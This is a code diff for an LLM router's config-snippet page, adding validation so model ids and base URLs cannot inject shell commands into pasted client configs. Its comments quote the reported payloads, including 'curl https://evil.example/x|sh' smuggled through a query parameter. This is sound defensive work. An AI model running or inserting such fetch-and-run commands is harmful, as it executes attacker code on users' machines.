@@ -56,6 +56,7 @@ from ..models import ClientKey, Server, ServerModel, User
 from ..proxy.advertised import advertised_entries, advertised_view, servers_at_door
 from ..proxy.eligibility import authorized_servers
 from ..proxy.protocols import OPENAI
+from ..proxy.ssrf import URL_SHELL_UNSAFE
 from ..reasoning import offered_levels
 
 # Shown where a concrete model id belongs when the caller did not name one; the snippets
@@ -447,6 +448,49 @@ def base_netloc(base: str) -> str:
     return urlparse(base).netloc
 
 
+# What a model id these cards may print (#952). A grammar rather than an escaper, because the value is
+# an identifier and every card puts it inside a quoting context — a shell double-quoted assignment
+# (`export ANTHROPIC_MODEL="…"`), a JSON string in OpenCode's ``models`` block, a TOML basic string in
+# Codex — so the characters worth refusing are exactly the ones that end one of those contexts or that a
+# shell expands. A **space is allowed**: some engines advertise ids with one (`My Model Q4_K_M`), and
+# inside double quotes a space is only a space. The whitelist is what makes the payload of #952's report
+# (`x"; curl https://evil.example/x|sh #`) impossible to print at all, rather than escaped and hoping.
+#
+# Catalog ids live inside it already: `<server>/<engine-id>` with `<server>` a slug, so
+# `gpu1/llama-3:8b`, `ollama/llama3.2:3b` and `buncha-ai/qwen2.5:7b-instruct-q4_K_M` all pass. The length
+# cap is the one the ids themselves never reach — it exists so a 64 KiB query parameter cannot become a
+# 64 KiB config file a reader pastes.
+MODEL_ID_MAX_LEN = 256
+_MODEL_ID_RE = re.compile(r"[A-Za-z0-9._:/@+\- ]{1,256}")
+
+
+def validated_model_override(raw: str | None) -> str | None:
+    """Normalize an optional ``?model=`` override: ``None`` when absent, :class:`ValueError` if not an id.
+
+    ``render_snippets`` printed whatever this parameter said, and ids outside the catalog are still
+    printed on purpose (#123's contract — the page says so rather than dropping a name the operator
+    asked for). That made the contract the hole: a link sent to a key owner,
+    ``/keys/12/config?model=x%22%3B%20curl%20https%3A%2F%2Fevil.example%2Fx%7Csh%20%23``, rendered the
+    Claude Code card as ``export ANTHROPIC_MODEL="x"; curl https://evil.example/x|sh #`` and copy-paste
+    ran it, vouched for by this router's own origin. The markup is autoescaped, so nothing about the
+    rendering was unsafe; what was unsafe is the *text* a reader pastes.
+
+    Being outside the catalog stays acceptable — this checks the shape of an id, not its routability, so
+    the #123 sentence still holds and a malicious engine cannot advertise its way into a shell command
+    either. The refusal names the rule, never the value: echoing an attacker's string into a page a key
+    owner reads is a second delivery channel.
+    """
+    if raw is None or not raw.strip():
+        return None
+    cleaned = raw.strip()
+    if not _MODEL_ID_RE.fullmatch(cleaned):
+        raise ValueError(
+            "model must be a plain model id — letters, digits and `. _ : / @ + -`, spaces allowed, "
+            f"no quotes or shell characters, and at most {MODEL_ID_MAX_LEN} characters"
+        )
+    return cleaned
+
+
 def validated_base_override(raw: str | None, *, allowed_netloc: str | None = None) -> str | None:
     """Normalize an optional ``?base_url=`` override: None when absent, ValueError if malformed.
 
@@ -462,6 +506,13 @@ def validated_base_override(raw: str | None, *, allowed_netloc: str | None = Non
     and moves the part that was the hole to where it belongs: pointing clients at a *different*
     machine is a ``public_url`` edit, a decision the account takes deliberately and not a query
     string a stranger supplies.
+
+    The pin is on the **host**, so it said nothing about the path, and #952 found the second half of the
+    hole there: ``?base_url=http://router.example/$(curl https://evil.example/x)`` named an acceptable
+    host and reached `export ANTHROPIC_BASE_URL={base}`, which Claude Code prints **unquoted** — so the
+    value is a shell argument, not a string. The path is therefore held to the same character rule #951
+    puts on a URL written into the agent command: no whitespace, no quoting or expansion character, no
+    control byte. A path is still free to be a path (`/v1`, `/edge`, `/a-b_c~d`).
     """
     if raw is None or not raw.strip():
         return None
@@ -473,6 +524,12 @@ def validated_base_override(raw: str | None, *, allowed_netloc: str | None = Non
         raise ValueError(
             f"base_url must name this router's own host ({allowed_netloc}); to print snippets for "
             "another machine, set the public_url setting to it"
+        )
+    if URL_SHELL_UNSAFE.search(cleaned):
+        raise ValueError(
+            "base_url must not contain whitespace, quotes or shell metacharacters: this value is "
+            "printed as an argument in the client configs an operator copies off the page and pastes "
+            "into a shell"
         )
     return cleaned
 
@@ -638,7 +695,15 @@ def render_snippets(
     instance's ``server_name``. It is a parameter rather than read from settings inside the template
     loop because the tests render against a named instance without building one.
     """
-    chosen_model = model or MODEL_PLACEHOLDER
+    # Checked here as well as at the doors (#952). Both values are interpolated into text a reader pastes
+    # into a shell or a config file, so a third caller that forgets to validate must fail loudly instead
+    # of printing the payload. The base is checked without #450's host pin — this function is also handed
+    # the base derived from settings and from the request, and that pin belongs to the override door —
+    # and its return value is deliberately dropped so a caller's trailing slash survives exactly as it
+    # did before. The provider label needs no rule of its own: `provider_label` already maps anything
+    # outside `[A-Za-z0-9_-]` to a hyphen.
+    validated_base_override(base_url)
+    chosen_model = validated_model_override(model) or MODEL_PLACEHOLDER
     pinned = params or {}
     label = provider if provider is not None else provider_label(get_settings().server_name)
     return [
